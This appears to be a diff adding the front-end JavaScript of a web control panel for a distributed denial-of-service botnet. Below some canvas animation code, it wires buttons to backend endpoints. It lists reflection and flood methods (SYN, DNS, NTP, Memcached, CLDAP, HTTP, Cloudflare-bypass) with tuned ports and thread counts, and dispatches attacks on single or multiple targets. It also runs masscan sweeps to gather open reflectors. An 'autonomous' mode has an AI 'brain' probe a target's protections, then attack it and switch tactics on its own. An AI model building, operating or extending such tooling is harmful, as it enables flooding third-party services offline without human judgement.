+        angle3 += speed * 0.88 * dt;
+        angle4 -= speed * 0.55 * dt;
+        pulsePhase += dt * (2.2 + currentEvo * 0.6);
+
+        var gridEl = document.getElementById("mainGrid");
+        if (bigBang.active && bigBang.t >= 0.18 && bigBang.t < 0.65) {
+          var shakeMag = (1 - (bigBang.t - 0.18) / 0.47) * 7;
+          var sx = (Math.random() - 0.5) * shakeMag;
+          var sy = (Math.random() - 0.5) * shakeMag;
+          gridEl.style.transform = "translate(" + sx.toFixed(1) + "px, " + sy.toFixed(1) + "px)";
+        } else {
+          gridEl.style.transform = "none";
+        }
+
+        sampleTimer += dt;
+        if (sampleTimer > 0.12) {
+          sampleTimer = 0;
+          var val = Math.min(0.98, 0.15 + (Math.min(MAX_GEAR, currentEvo) / MAX_GEAR) * 0.68 + (Math.random() - 0.5) * 0.08 + burst * 0.03 + (bangBoost > 0 ? 0.25 : 0));
+          teleHistory.push(val);
+          teleHistory.shift();
+        }
+
+        document.getElementById("rpmBadge").innerText = "V2.0";
+        // metricFreq 已交给攻击数据(RPS)展示, 动画不覆盖
+        document.getElementById("progText").innerText = "7 / 7 模块";
+
+        var theme = themes[themeIndex];
+        ctx.clearRect(0, 0, width, height);
+
+        ctx.save();
+        ctx.translate(cx, cy);
+        ctx.globalCompositeOperation = "lighter";
+
+        var ambientR = maxR * (0.45 + currentEvo * 0.08);
+        var ambGrad = ctx.createRadialGradient(0, 0, maxR * 0.04, 0, 0, ambientR);
+        ambGrad.addColorStop(0, theme.glow);
+        ambGrad.addColorStop(0.55, "rgba(217, 70, 239, 0.12)");
+        ambGrad.addColorStop(1, "transparent");
+        ctx.fillStyle = ambGrad;
+        ctx.beginPath();
+        ctx.arc(0, 0, ambientR, 0, Math.PI * 2);
+        ctx.fill();
+
+        var w2 = Math.max(0, currentEvo);
+        var w3 = Math.max(0, currentEvo - 1);
+        var w4 = Math.max(0, currentEvo - 2);
+        var w5 = Math.max(0, currentEvo - 3);
+        var w6 = Math.max(0, currentEvo - 4);
+        var w7 = Math.max(0, currentEvo - 5);
+
+        var r1 = maxR * 0.175;
+        var r2In = r1 * 1.24, r2Out = maxR * 0.31;
+        var r3In = r2Out + 5, r3Out = maxR * 0.40;
+        var r4Root = r3Out + 3, r4Tip = maxR * 0.49;
+        var r5In = r4Tip + 12, r5Out = maxR * 0.61;
+        var r6In = r5Out + 4, r6Out = maxR * 0.76;
+
+        drawLevel1Core(r1, angle1, angle2, pulsePhase, theme, 1.0);
+        drawLevel2Sectors(r2In, r2Out, angle2 * 0.75, angle1, angle3, theme, w2);
+        drawLevel3Chevrons(r3In, r3Out, angle1 * 1.4, angle2, theme, w3);
+        drawLevel4Gear(r4Root, r4Tip, angle4 * 0.9, angle1, theme, w4, true);
+        drawLevel5Tracks(r5In, r5Out, angle3 * 0.95, angle2, theme, w5);
+
+        for (var p = 0; p < orbitParticles.length; p++) {
+          var pt = orbitParticles[p];
+          pt.angle += pt.speed * (0.55 + currentEvo * 0.32) * dt;
+          var pAlpha = Math.min(1, Math.max(0, currentEvo + 0.5 - pt.minStage));
+          if (pAlpha > 0.05) {
+            var pr = maxR * pt.distRatio;
+            ctx.save();
+            ctx.globalAlpha = pAlpha * 0.85;
+            ctx.fillStyle = p % 2 === 0 ? theme.primary : theme.core;
+            ctx.beginPath();
+            ctx.arc(Math.cos(pt.angle) * pr, Math.sin(pt.angle) * pr, pt.size, 0, Math.PI * 2);
+            ctx.fill();
+            ctx.restore();
+          }
+        }
+
+        drawLevel6Architect(r6In, r6Out, angle2 * 0.45, theme, w6);
+
+        for (var s = shockwaves.length - 1; s >= 0; s--) {
+          var sw = shockwaves[s];
+          sw.r += maxR * 1.5 * dt;
+          sw.alpha -= 1.2 * dt;
+          if (sw.alpha <= 0) {
+            shockwaves.splice(s, 1);
+            continue;
+          }
+          ctx.save();
+          ctx.beginPath();
+          ctx.arc(0, 0, sw.r, 0, Math.PI * 2);
+          ctx.strokeStyle = "#ffffff";
+          ctx.globalAlpha = sw.alpha;
+          ctx.lineWidth = sw.width * sw.alpha;
+          ctx.stroke();
+          ctx.restore();
+        }
+
+        ctx.restore();
+
+        var stageRect = stageEl.getBoundingClientRect();
+        var absCx = stageRect.left + cx;
+        var absCy = stageRect.top + cy;
+
+        drawCircuitLinks(theme, Math.min(1, Math.max(0, w5 * 0.5 + w6 * 0.5)), pulsePhase);
+        renderLevel7BigBangAndCorona(absCx, absCy, r6Out, angle1, theme, w7, dt);
+        drawMiniCharts(theme, pulsePhase, currentEvo / 2);
+
+        requestAnimationFrame(loop);
+      }
+
+      requestAnimationFrame(loop);
+    })();
+
+    /* ===== 攻击任务接入（按钮/表单/面板数据，不动动画渲染逻辑） ===== */
+    (function () {
+      // 使用当前页面的地址，兼容 HTTPS、域名和反向代理。
+      var API = window.location.origin;
+      var L4 = ["UDP","SYN","TCP","CONNECTION","CPS","DNS","NTP","MEM","CLDAP","CHAR","ARD","RDP","SNMP","SSDP","TFTP","COAP","STUN","MDNS","WS-DD","RIPV1"];
+      var L7 = ["GET","POST","HTTPS","CFGETS","CFHTTPS","H2RST","WS","WSS","MQTTWS"];
+      // B ???????? DPDK/XDP ???????????????? DPDK ???????
+      var HAS_B = ["UDP","SYN","TCP","CONNECTION","CPS","DNS","NTP","MEM","CLDAP","CHAR","ARD","RDP","SNMP","SSDP","TFTP","COAP","STUN","MDNS","WS-DD","RIPV1","GET","POST","HTTPS","CFGETS","CFHTTPS","H2RST","WS","WSS","MQTTWS"];
+      var attackStartTs = 0, attackDuration = 0;
+
+      // 填充方法下拉
+
+      var sel = document.getElementById("atkMethod");
+      // 各方法最优默认并发(实测校准): 反射主放大向量用2, 其余4
+      var optimalThreads = {
+        "DNS":2, "NTP":2, "MEM":2, "CLDAP":2, "SNMP":2,
+        "UDP":4, "SYN":4, "TCP":4, "CONNECTION":4, "CPS":4,
+        "CHAR":4, "ARD":4, "RDP":4, "SSDP":4, "TFTP":4, "COAP":4,
+        "STUN":4, "MDNS":4, "WS-DD":4, "RIPV1":4,
+        "GET":4, "POST":4, "HTTPS":4, "CFGETS":4, "CFHTTPS":4,
+        "H2RST":4, "WS":500, "WSS":500, "MQTTWS":500
+      };
+
+      var optimalPorts = {"DNS":53,"NTP":123,"MEM":11211,"CLDAP":389,"SNMP":161,"SSDP":1900,"TFTP":69,"COAP":5683,"MDNS":5353,"STUN":3478,"ARD":3283,"WS-DD":3702,"CHAR":19,"RIPV1":520};
+      var selAuto = function(){
+        var m = sel.value;
+        var def = optimalThreads[m] || 4;
+        document.getElementById("atkThreads").value = def;
+        if (optimalPorts[m]) { document.getElementById("atkPort").value = optimalPorts[m]; } else { document.getElementById("atkPort").value = 80; }
+      };
+      if (!sel._auto) { sel._auto = true; sel.addEventListener("change", selAuto); }
+
+      var og4 = sel.querySelector("optgroup[label='L4 四层']");
+      var og7 = sel.querySelector("optgroup[label='L7 七层']");
+      L4.forEach(function(m){ var o=document.createElement("option"); o.value=m; o.textContent=HAS_B.indexOf(m)>=0?(m+" [B]"):m; og4.appendChild(o); });
+      L7.forEach(function(m){ var o=document.createElement("option"); o.value=m; o.textContent=HAS_B.indexOf(m)>=0?(m+" [B]"):m; og7.appendChild(o); });
+      sel.value = "SYN";
+
+      function atkPushLog(msg){ var d=new Date(); var t=d.toTimeString().split(" ")[0]; var lb=document.getElementById("logBox"); var line=document.createElement("div"); line.innerHTML="<span style='color:#00f0ff'>["+t+"]</span> "+msg; lb.appendChild(line); if(lb.children.length>200) lb.removeChild(lb.firstChild); lb.scrollTop=lb.scrollHeight; }
+
+      // 真实节点列表（替换动画里 hardcode 的假数据）
+      var realNodes = [];
+      // 节点在线统计（供 badges / metricNodes 使用）
+      var nodesOnlineCnt = 0, nodesTotalCnt = 0;
+      function renderNodes(statusMap){
+        var list = document.getElementById("nodeList");
+        list.innerHTML = "";
+        var online = 0, total = 0;
+        for (var i = 0; i < realNodes.length; i++) {
+          var n = realNodes[i];
+          var nd = (statusMap && statusMap[n.ip]) ? statusMap[n.ip] : {status:"offline"};
+          total++;
+          var rawSt = String(nd.status || "unknown").toLowerCase();
+          var offline = (rawSt !== "online" && rawSt !== "active" && rawSt !== "up");
+          var active = (rawSt === "active" && (nd.procs > 0));
+          if (!offline) online++;
+          var dot = active ? "#d946ef" : (offline ? "#ff2a5f" : "#00ff9d");
+          var stText = active ? "⚡执行中" : (offline ? "状态未知或离线" : "●在线");
+          // 去掉无用的"3核/负载"(每节点都一样), 只保留进程数 + 内存
+          var extra = "进程×" + (nd.procs||0);
+          if(nd.mem_u !== undefined && nd.mem_t){ extra += " · 内存 " + nd.mem_u + "/" + nd.mem_t + "MB";
+          } else if(nd.load !== undefined){ extra += " · 负载 " + nd.load; }
+          var div = document.createElement("div");
+          div.className = "node-item" + (active ? " active" : "");
+          div.innerHTML =
+            "<div class='node-top'><span class='node-name'>● " + n.name + "</span><span class='node-ip'>" + n.ip + "</span></div>" +
+            "<div style='font-size:9px;color:" + dot + ";margin-top:2px;'>" + stText + " · " + extra + "</div>" +
+            "<div class='node-bar-bg'><div class='node-bar-fill' style='width:" + (active?90:(offline?6:20)) + "%'></div></div>";
+          list.appendChild(div);
+        }
+        nodesOnlineCnt = online; nodesTotalCnt = total;
+        var badge = document.getElementById("nodeBadge");
+        if (badge) badge.innerText = online + "/" + total + " 台在线";
+      }
+
+      var healthState = null;
+      var lastNodeSummary = null;
+      function setBackendBadge(ok, label){
+        var el=document.getElementById("backendBadge");
+        if(el){ el.textContent=label; el.style.color=ok ? "#00ff9d" : "#ff2a5f"; }
+      }
+      function checkBackendHealth(){
+        if(API === "null"){
+          setBackendBadge(false,"请从服务器打开页面");
+          if(healthState !== false) atkPushLog("请通过服务器地址打开页面，不能直接打开本地 HTML 文件");
+          healthState=false;
+          return;
+        }
+        fetch(API+"/api/health", {cache:"no-store"}).then(function(r){
+          if(!r.ok) throw new Error("HTTP "+r.status);
+          if((r.headers.get("content-type")||"").indexOf("text/html")>=0) throw new Error("健康接口返回了网页");
+          return r.text();
+        }).then(function(){
+          if(healthState !== true) atkPushLog("后端健康检查通过："+API);
+          healthState = true;
+          setBackendBadge(true,"后端在线");
+        }).catch(function(err){
+          if(healthState !== false) atkPushLog("后端连接异常："+String(err.message||err)+"（"+API+"）");
+          healthState = false;
+          setBackendBadge(false,"后端离线");
+          realNodes=[];
+          renderNodes({});
+        });
+      }
+      function login(cb){ renderNodes({}); checkBackendHealth(); setInterval(checkBackendHealth, 5000); cb(); }
+
+      // 多目标切换：multi 模式显示 textarea，其余模式显示单行输入
+      function onModeChange(){
+        var mode = document.getElementById("atkMode").value;
+        var single = document.getElementById("atkTarget");
+        var multi = document.getElementById("atkTargets");
+        if (mode === "multi") {
+          single.style.display = "none";
+          multi.style.display = "block";
+        } else {
+          single.style.display = "";
+          multi.style.display = "none";
+        }
+      }
+      document.getElementById("atkMode").addEventListener("change", onModeChange);
+      onModeChange();
+
+      // 拆分目标字符串：支持换行 / 逗号(中英文) / 空白分隔，返回去重后的数组。
+      // 每个目标可为 "IP:端口" / "域名:端口"(如 1.1.1.1:80、example.com:443) 或裸主机，
+      // 返回 [{target, port}]；带 ":数字端口" 后缀则拆分出 port，否则 port=0(用顶部端口兜底)。
+      function parseTargets(raw){
+        if (!raw) return [];
+        var out = [];
+        var seen = {};
+        var toks = raw.split(/[\r\n,，\s]+/);
+        for (var i = 0; i < toks.length; i++) {
+          var s = toks[i].trim();
+          if (!s) continue;
+          var target = s, port = 0;
+          // 仅当无协议前缀(L7 URL 端口写在 URL 内，不拆)且尾部为 ":数字" 时视为 host:port。
+          if (!/^(https?:\/\/|wss?:\/\/)/i.test(s)) {
+            var m = /^(.*):(\d{1,5})$/.exec(s);
+            if (m && m[1] && m[1].indexOf(':') < 0) {
+              var p = parseInt(m[2], 10);
+              if (p >= 1 && p <= 65535) { target = m[1]; port = p; }
+            }
+          }
+          if (seen[target]) continue;
+          seen[target] = true;
+          out.push({ target: target, port: port });
+        }
+        return out;
+      }
+
+      function validTarget(method, target){
+        var isL4 = L4.indexOf(method) >= 0;
+        if (isL4) {
+          var h = target.toLowerCase();
+          ["wss://","ws://","https://","http://"].forEach(function(p){ if(h.indexOf(p)===0) h=h.slice(p.length); });
+          h = h.split("/")[0].split(":")[0];
+          return /^\d{1,3}(\.\d{1,3}){3}$/.test(h) ? "" : "L4 目标必须是纯数字 IP";
+        } else {
+          return /^(https?:\/\/|wss?:\/\/)/i.test(target) ? "" : "L7 目标必须带协议前缀";
+        }
+      }
+
+      function doAttack(){
+        var method = sel.value;
+        var mode = document.getElementById("atkMode").value;
+        var headersTxt = document.getElementById("atkHeaders").value.trim();
+        var port = parseInt(document.getElementById("atkPort").value)||80;
+        var duration = parseInt(document.getElementById("atkDuration").value)||30;
+        var threads = parseInt(document.getElementById("atkThreads").value)||200;
+
+        // multi 模式：读取 textarea 里的一行一个目标，拆分/去重/解析端口；否则读取单行输入
+        var targets = [];
+        if (mode === "multi") {
+          targets = parseTargets(document.getElementById("atkTargets").value);
+          if (!targets.length) { atkPushLog("<b style='color:#ff2a5f'>多目标模式请至少填一个目标（一行一个）</b>"); return; }
+        } else {
+          var single = document.getElementById("atkTarget").value.trim();
+          if (!single) { atkPushLog("<b style='color:#ff2a5f'>请先填目标</b>"); return; }
+          targets = [{ target: single, port: port }];
+        }
+
+        // 合规校验：multi 模式对每个目标都做 L4/L7 校验；smart/autonomous 额外要求协议前缀
+        if (mode === "smart" || mode === "autonomous") {
+          for (var si = 0; si < targets.length; si++) {
+            if (!/^(https?:\/\/|wss?:\/\/)/i.test(targets[si].target)) {
+              atkPushLog("<b style='color:#ff2a5f'>智能攻击目标必须带协议前缀：</b>" + targets[si].target);
+              return;
+            }
+          }
+        } else {
+          for (var vi = 0; vi < targets.length; vi++) {
+            var err = validTarget(method, targets[vi].target);
+            if (err) { atkPushLog("<b style='color:#ff2a5f'>" + err + "：</b>" + targets[vi].target); return; }
+          }
+        }
+
+        var body = { mode:mode, method:method, port:port, duration:duration, threads:threads };
+        if (mode === "multi") {
+          // 旧格式 targets(裸主机字符串) 保持兼容；targets_with_ports 携带每个目标的端口(0=用顶部默认)。
+          var hostOnly = [], withPorts = [];
+          for (var ti = 0; ti < targets.length; ti++) {
+            hostOnly.push(targets[ti].target);
+            withPorts.push({ target: targets[ti].target, port: targets[ti].port });
+          }
+          body.targets = hostOnly;
+          body.targets_with_ports = withPorts;
+        } else {
+          body.target = targets[0].target;
+        }
+        if(headersTxt) body.headers = headersTxt;
+
+        var logLabel = (mode === "multi") ? (targets.length + " 个目标") : targets[0].target;
+
+        fetch(API+"/api/attack_all",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(body)}).then(function(r){return r.json();}).then(function(d){
+          if(d && (d.ok || d.ok===undefined) && !(d.error)){ 
+            attackStartTs = Date.now(); attackDuration = body.duration;
+            atkPushLog("<b style='color:#00ff9d'>攻击已下发 "+method+" → "+logLabel+" ("+body.threads+"并发 "+body.duration+"s)</b>");
+          } else { atkPushLog("<b style='color:#ff2a5f'>下发失败: "+(d&&(d.message||d.error)||"")+"</b>"); }
+        }).catch(function(){atkPushLog("<b style='color:#ff2a5f'>请求异常</b>");});
+      }
+
+      function doStop(){ fetch(API+"/api/stop",{method:"POST",headers:{"Content-Type":"application/json"},body:"{}"}).then(function(){ attackStartTs=0; atkPushLog("已停止攻击"); var i=0; var iv=setInterval(function(){ var dv=document.getElementById("btnDevolve"); if(dv) dv.click(); i++; if(i>=8){ clearInterval(iv); } },80); }).catch(function(){atkPushLog("停止异常");}); }
+
+      // 大脑对话窗口：输入框 -> 消息列表显示来回，带记忆，大脑真查真做。
+      function brainChatSend(){
+        var input = document.getElementById("brainChatInput");
+        var box = document.getElementById("brainChatBox");
+        var q = (input && input.value ? input.value.trim() : "");
+        if(!q) return;
+        if(box){ var d=document.createElement("div"); d.style.marginBottom="4px"; d.innerHTML="<span style='color:#00ff9d'>▶ 大哥：</span>"+q.replace(/</g,"&lt;"); box.appendChild(d); box.scrollTop=box.scrollHeight; }
+        if(input) input.value="";
+        var thinking = document.createElement("div"); thinking.id="brainThinking"; thinking.innerHTML="<span style='color:#5c8aa6'>● 大脑思考中…</span>"; if(box){box.appendChild(thinking);box.scrollTop=box.scrollHeight;}
+        fetch(API+"/api/brain_chat",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({message:q})}).then(function(r){return r.json();}).then(function(d){
+          var t=document.getElementById("brainThinking"); if(t) t.remove();
+          var c=(d&&(d.content||d.reply||""))||"无回复";
+          if(box){ var e=document.createElement("div"); e.style.marginBottom="4px"; e.innerHTML="<span style='color:#d946ef'>● 大脑：</span>"+c.replace(/</g,"&lt;").replace(/\n/g,"<br>"); box.appendChild(e); box.scrollTop=box.scrollHeight; }
+          atkPushLog("<span style='color:#d946ef'>● 大脑：</span>"+c.replace(/</g,"&lt;"));
+        }).catch(function(){ var t=document.getElementById("brainThinking"); if(t) t.remove(); if(box){box.innerHTML+="<div style='color:#ff2a5f'>请求异常</div>";} });
+      }
+      function doBrain(){ brainChatSend(); }
+
+      // 底部按钮接管：发起攻击 = btnAuto，停止 = btnReset，大脑 = btnBrain
+      document.getElementById("btnAuto").onclick = function(e){ doAttack(); };
+      document.getElementById("btnReset").onclick = function(){ doStop(); };
+      document.getElementById("btnBrain").onclick = function(){ var i=document.getElementById("brainChatInput"); if(i){ i.focus(); i.scrollIntoView({behavior:"smooth",block:"center"}); } };
+      var bbs = document.getElementById("btnBrainSend"); if(bbs) bbs.onclick = function(){ brainChatSend(); };
+      var bci = document.getElementById("brainChatInput"); if(bci) bci.addEventListener("keydown", function(e){ if(e.key==="Enter"){ e.preventDefault(); brainChatSend(); } });
+
+      // 智能探测目标 = btnEvolve（探测目标防护/协议/攻击面）
+      document.getElementById("btnEvolve").onclick = function(){
+        var target = document.getElementById("atkTarget").value.trim();
+        if(!target){ target = prompt("目标(域名或IP)：", ""); if(!target) return; document.getElementById("atkTarget").value = target; }
+        atkPushLog("<b>智能探测目标：</b>" + target + " ...");
+        fetch(API+"/api/recon",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({target:target})}).then(function(r){return r.json();}).then(function(d){
+          if(d && d.error){ atkPushLog("<b style='color:#ff2a5f'>探测失败：</b>"+(d.message||d.error)); return; }
+          var pro = (d.protections && d.protections.length) ? d.protections.join(",") : "无防护";
+          var fw = d.firewall || "none";
+          var ips = (d.ips && d.ips.length) ? d.ips.join(",") : "-";
+          var svc = (d.services && d.services.length) ? d.services.join(",") : "-";
+          atkPushLog("<b style='color:#00ff9d'>探测结果：</b>防护="+pro+" | 防火墙="+fw+" | IP="+ips+" | 服务="+svc);
+          // 探测完自动发起自主攻击(autonomous): 用你填的时长/并发, 大脑自己决策怎么打、打不动自动换招
+          var dur = parseInt(document.getElementById("atkDuration").value)||30;
+          var th  = parseInt(document.getElementById("atkThreads").value)||200;
+          var abody = { mode:"autonomous", method:document.getElementById("atkMethod").value, target:target, port:parseInt(document.getElementById("atkPort").value)||80, duration:dur, threads:th, max_rounds:10 };
+          atkPushLog("<b>自主战役启动：</b>目标="+target+" 每轮时长="+dur+"s 并发="+th);
+          fetch(API+"/api/attack",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(abody)}).then(function(r){return r.json();}).then(function(a){
+            if(a && a.ok){ atkPushLog("<b style='color:#00ff9d'>自主攻击已下发</b>，大脑将自动决策/换招"); attackStartTs=Date.now(); }
+            else { atkPushLog("<b style='color:#ff2a5f'>自主攻击下发失败：</b>"+(a&&a.message||JSON.stringify(a))); }
+          }).catch(function(){ atkPushLog("<b style='color:#ff2a5f'>自主攻击请求异常</b>"); });
+        }).catch(function(){ atkPushLog("<b style='color:#ff2a5f'>探测请求异常</b>"); });
+      };
+
+      // 扫描反射器（一键：填类型+数量 → 自动扫网段 → 自动精筛 → 自动归纳写文件）
+      var scanTimer = null;
+      function stopScanPoll(){ if(scanTimer){ clearInterval(scanTimer); scanTimer = null; } }
+      document.getElementById("btnScanReflect").onclick = function(){
+        var types = prompt("反射器类型(逗号分隔, 如 DNS,NTP,MEM,CLDAP 或留空=全部)：", "");
+        var count = prompt("扫描数量(候选IP数)：", "200");
+        var tlist = [];
+        if(types && types.trim()){ tlist = types.split(/[,，\s]+/).filter(Boolean).map(function(s){return s.toUpperCase();}); }
+        atkPushLog("启动自动扫描反射器(" + (tlist.length?tlist.join(","):"全部类型") + ", " + count + "候选)");
+        fetch(API+"/api/scan/distributed",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({types:tlist, count:parseInt(count)||200})}).then(function(r){return r.json();}).then(function(d){
+          if(d && (d.started || d.distributed)){
+            atkPushLog("<b style='color:#00ff9d'>扫描已启动</b>，分布式扫描, 网段="+(d.segment||"?")+" 分片="+((d.shards&&d.shards.length)||0)+" 节点="+(d.nodes||0)+"");
+            // 轮询进度: 每 3 秒查 scan/status + reflectors, 显示进度和扫到数量
+            stopScanPoll();
+            var poll=0;
+            scanTimer=setInterval(function(){
+              poll++;
+              fetch(API+"/api/scan/status").then(function(r){return r.json();}).then(function(st){
+                if(st && st.scanning){
+                  // total>0 时显示真实 "progress/total"; masscan 探活阶段(total 暂为 0)显示已探到的量
+                  var totalTxt = (st.total>0) ? (st.progress+"/"+st.total) : (st.progress+"(探活中…)");
+                  atkPushLog("📡扫描进度 " + totalTxt + " · 已找到 "+(st.found||0)+" 个(段 "+st.current_segment+")");
+                } else {
+                  stopScanPoll();
+                  fetch(API+"/api/reflectors").then(function(r){return r.json();}).then(function(re){
+                    atkPushLog("<b style='color:#00ff9d'>扫描完成，反射器总数 "+(re&&re.count||0)+" 个，已归纳进库</b>");
+                  }).catch(function(){});
+                }
+                if(poll>100){ stopScanPoll(); }
+              }).catch(function(){ if(poll>100)stopScanPoll(); });
+            },3000);
+          }
+        }).catch(function(){ atkPushLog("扫描请求异常"); });
+      };
+
+      // 停止扫描：结束 masscan 进程 + Scanning=false + cancel 扫描 goroutine
+      document.getElementById("btnStopScan").onclick = function(){
+        stopScanPoll();
+        atkPushLog("正在停止扫描…");
+        fetch(API+"/api/reflectors/stop_scan",{method:"POST",headers:{"Content-Type":"application/json"},body:"{}"}).then(function(r){return r.json();}).then(function(d){
+          atkPushLog("<b style='color:#00ff9d'>扫描已停止</b>" + (d&&d.stopped ? "（masscan 进程已结束）" : ""));
+        }).catch(function(){ atkPushLog("<b style='color:#ff2a5f'>停止扫描请求异常</b>"); });
+      };
+
+      // 实时刷新：状态 + 倒计时 + 4 面板真实数据
+      // 注意：后端 /api/status 在攻击中 total/rps/status_codes 常为 0/空，
+      // 这里在前端根据 ok/fail 累加自行计算 total 与 rps，保证面板真实显示。
+      var lastTotal = -1, lastRpsTs = 0, rpsCache = 0;
+      function fmtCount(v){
+        v = v || 0;
+        if (v >= 1000000000) return (v/1000000000).toFixed(2)+"B";
+        if (v >= 1000000) return (v/1000000).toFixed(2)+"M";
+        if (v >= 1000) return (v/1000).toFixed(1)+"K";
+        return String(v);
+      }
+      function updateStatusUI(d){
+        if(!d) return;
+        var info = document.getElementById("atkInfo");
+        var titleEl = document.getElementById("hudStageTitle");
+        var descEl = document.getElementById("hudStageDesc");
+        var ok = d.ok || 0;
+        var fail = d.fail || 0;
+        // 真实累计请求数：优先后端 total，缺失/为0时用 ok+fail 兜底
+        var total = (typeof d.total === "number" && d.total > 0) ? d.total : (ok + fail);
+        // rps：优先后端，为0时用 total 差值计算
+        var rps = d.rps || 0;
+        var nowTs = Date.now();
+        if (lastTotal >= 0 && total >= lastTotal) {
+          var dtSec = (nowTs - lastRpsTs) / 1000;
+          if (dtSec > 0.2) {
+            var instRps = (total - lastTotal) / dtSec;
+            rps = Math.max(rps, Math.round(instRps));
+            rpsCache = rps;
+          } else {
+            rps = rpsCache;
+          }
+        }
+        lastTotal = total; lastRpsTs = nowTs;
+
+        if(d.running){
+          var remain = 0;
+          if(attackStartTs && attackDuration) remain = Math.max(0, attackDuration - Math.floor((Date.now()-attackStartTs)/1000));
+          else if(d.duration && d.started_at) remain = Math.max(0, d.duration - Math.floor(Date.now()/1000 - d.started_at));
+          else remain = d.duration || 0;
+
+          if(titleEl) titleEl.innerText = "⚡ "+(d.method||"")+" → "+(d.target||"");
+          if(descEl) descEl.innerText = (d.threads||"")+" 并发 · "+(d.duration||"")+" 秒 · 倒计时 "+remain+"s · "+rps+" rps";
+
+          var warnZero = (total === 0) ? " <b style='color:#ff2a5f'>⚠零发包·疑似未执行</b>" : "";
+          info.innerHTML = "<b style='color:#00ff9d'>攻击中</b> · <span style='color:#00f0ff'>"+fmtCount(total)+"</span> 请求 · "+rps+" rps"+warnZero;
+
+          var me=document.getElementById("metricEnergy"); if(me) me.innerText = fmtCount(total);
+          // 在线数：优先后端 nodes_online；为空/0 时用 /api/nodes 实时统计
+          var online = (typeof d.nodes_online === "number" && d.nodes_online > 0) ? d.nodes_online : nodesOnlineCnt;
+          var totalN = (typeof d.nodes_total === "number" && d.nodes_total > 0) ? d.nodes_total : nodesTotalCnt;
+          if (online === 0 && d.running) online = nodesOnlineCnt; // 后端偶尔在攻击初期报 0
+          var mn=document.getElementById("metricNodes"); if(mn) mn.innerText = online + "/" + totalN;
+          var mf=document.getElementById("metricFreq"); if(mf) mf.innerText = rps + " rps";
+
+          // 成功率 = ok/(ok+fail)
+          var totalReq = ok + fail;
+          var rate = totalReq > 0 ? Math.round(ok * 100 / totalReq) : 0;
+          var md=document.getElementById("metricDim"); if(md) md.innerText = "OK " + fmtCount(ok) + " / FAIL " + fmtCount(fail) + " (" + rate + "%)";
+          var nml = document.getElementById("nodeMetricLine");
+          if(nml) nml.innerText = "总请求 " + fmtCount(total) + " · 速率 " + rps + " rps · OK " + fmtCount(ok) + "/FAIL " + fmtCount(fail);
+
+          var scEl = document.getElementById("statusCodes");
+          if(scEl){
+            var sc = d.status_codes;
+            var keys = [];
+            for (var k in sc) if (Object.prototype.hasOwnProperty.call(sc, k)) keys.push(k);
+            if (sc && keys.length) {
+              var ps = [];
+              for (var i=0;i<keys.length;i++){ ps.push(keys[i]+":"+fmtCount(sc[keys[i]])); }
+              scEl.innerText = "状态码 " + ps.join("  ");
+            } else if (totalReq > 0) {
+              scEl.innerText = "状态码(后端未细分) · 成功 "+fmtCount(ok)+" / 失败 "+fmtCount(fail);
+            } else {
+              scEl.innerText = "攻击中… (等待首次响应)";
+            }
+          }
+
+          var items=document.querySelectorAll("#nodeList .node-item");
+          for(var i=0;i<items.length;i++){ items[i].classList.add("active"); }
+        } else {
+          var onl = nodesOnlineCnt || 0, ttl = nodesTotalCnt || 0;
+          if(!attackStartTs) info.innerHTML = "<span style='color:#00ff9d'>待命 — 未发起攻击</span> · <span style='color:#00f0ff'>节点 "+onl+"/"+ttl+" 在线</span> · <span style='color:#8cc4de'>"+fmtCount(total)+" 请求</span>";
+          else info.innerHTML = "已停止 · 节点 "+onl+"/"+ttl+" 在线";
+          // 空闲恢复：重置遥测面板为待命态
+          lastTotal = -1; rpsCache = 0;
+          if(titleEl) titleEl.innerText = "LEVEL 01 / 07 // 等离子脉冲奇点";
+          if(descEl) descEl.innerText = "高能等离子电弧 + 反向能量弧与双层微刻度内环";
+          var online = nodesOnlineCnt || (typeof d.nodes_online === "number" ? d.nodes_online : 0);
+          var totalN = nodesTotalCnt || (typeof d.nodes_total === "number" ? d.nodes_total : 0);
+          document.getElementById("metricEnergy").innerText = "0";
+          document.getElementById("metricNodes").innerText = online + "/" + totalN;
+          document.getElementById("metricFreq").innerText = "0 rps";
+          document.getElementById("metricDim").innerText = "--";
+          var scEl = document.getElementById("statusCodes");
+          if(scEl) scEl.innerText = "-- 无攻击 --";
+          var items=document.querySelectorAll("#nodeList .node-item");
+          for(var i=0;i<items.length;i++){ items[i].classList.remove("active"); }
+        }
+      }
+      login(function(){
+        // 拉真实节点状态(/api/nodes)更新节点列表
+        setInterval(function(){
+          if(healthState !== true) return;
+          fetch(API+"/api/nodes", {cache:"no-store"}).then(function(r){if(!r.ok) throw new Error("HTTP "+r.status); return r.json();}).then(function(d){
+          if(d && Array.isArray(d.nodes) && healthState === true){
+            var map={}; realNodes=[];
+            d.nodes.forEach(function(n){ if(n&&n.ip){ realNodes.push({name:n.name||n.ip,ip:n.ip}); map[n.ip]={status:n.status, procs:n.procs, cores:n.cpu_cores, load:n.load1, mem_u:n.mem_used_mb, mem_t:n.mem_total_mb}; } });
+            renderNodes(map);
+            var summary=nodesOnlineCnt+"/"+nodesTotalCnt;
+            if(summary!==lastNodeSummary){ atkPushLog("节点在线："+summary); lastNodeSummary=summary; }
+          } else if(healthState === true) throw new Error("节点数据格式不正确");
+          }).catch(function(err){
+            if(healthState !== true) return;
+            realNodes=[];
+            renderNodes({});
+            if(lastNodeSummary!=="error"){ atkPushLog("节点状态读取失败："+String(err.message||err)); lastNodeSummary="error"; }
+          });
+        }, 2000);
+        setInterval(function(){
+          if(healthState !== true) return;
+          fetch(API+"/api/status", {cache:"no-store"}).then(function(r){if(!r.ok) throw new Error("HTTP "+r.status); return r.json();}).then(function(d){
+            if(healthState !== true) return;
+            if(window.nmlStatusErrorShown) atkPushLog("状态接口已恢复");
+            window.nmlStatusErrorShown=false;
+            updateStatusUI(d);
+          }).catch(function(err){
+            if(healthState === true && !window.nmlStatusErrorShown){ atkPushLog("状态接口异常："+String(err.message||err)); window.nmlStatusErrorShown=true; }
+          });
+        }, 1000);
+      });
+
+      // 大脑状态面板：每 2.5 秒轮询 /api/brain_state（免鉴权），自动刷新
+      // 当前目标 / 最近工具调用 / 工作流步骤。
+      function escHtml(s){
+        return String(s == null ? "" : s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");
